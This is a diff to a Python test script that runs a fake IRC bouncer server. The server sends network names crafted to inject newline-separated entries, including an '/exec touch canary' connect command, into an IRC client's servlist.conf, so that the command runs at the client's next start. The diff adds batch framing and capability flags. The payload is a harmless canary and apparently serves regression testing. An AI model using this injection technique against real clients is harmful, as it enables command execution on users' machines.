@@ -1,4 +1,5 @@
 #!/usr/bin/env python3
+# SPDX-License-Identifier: MIT
 """A server that says it's a bouncer (anyone can) and names its networks so
 that they would add lines to servlist.conf: a connect command, which runs
 at the next start, /exec and all.
@@ -30,10 +31,11 @@ evil = r"C=exec\stouch\s" + canary.replace("\\", "/")
 longname = "L" * (2045 - len("N=Evil/")) + evil
 script = os.path.join(tmp, "script")
 with open(script, "w") as f:
+    f.write(":fake BATCH +l soju.im/bouncer-networks\n@batch=l ")
     f.write(r"BOUNCER NETWORK 1 name=one\n" + evil + r"\nF=8;host=h.example\n" + evil
             + r";nickname=me" + "N" * 300 + r"\r\n" + evil + ";state=connected\n")
-    f.write(f":fake BOUNCER NETWORK 2 name={longname};state=connected\n")
-    f.write(":bob!b@h PRIVMSG #t :after-bouncer\n")
+    f.write(f"@batch=l :fake BOUNCER NETWORK 2 name={longname};state=connected\n")
+    f.write(":fake BATCH -l\n:bob!b@h PRIVMSG #t :after-bouncer\n")
 
 
 def run(secs):
@@ -42,7 +44,7 @@ def run(secs):
     if os.path.exists(port):
         os.unlink(port)
     ircd = subprocess.Popen([sys.executable, os.path.join(here, "fake_ircd.py"), "--log",
-                             os.path.join(tmp, "server.log"), "--portfile", port, "--script", script])
+                             os.path.join(tmp, "server.log"), "--portfile", port, "--script", script, "--caps", "batch soju.im/bouncer-networks"])
     for _ in range(50):
         if os.path.exists(port) and open(port).read().strip():
             break
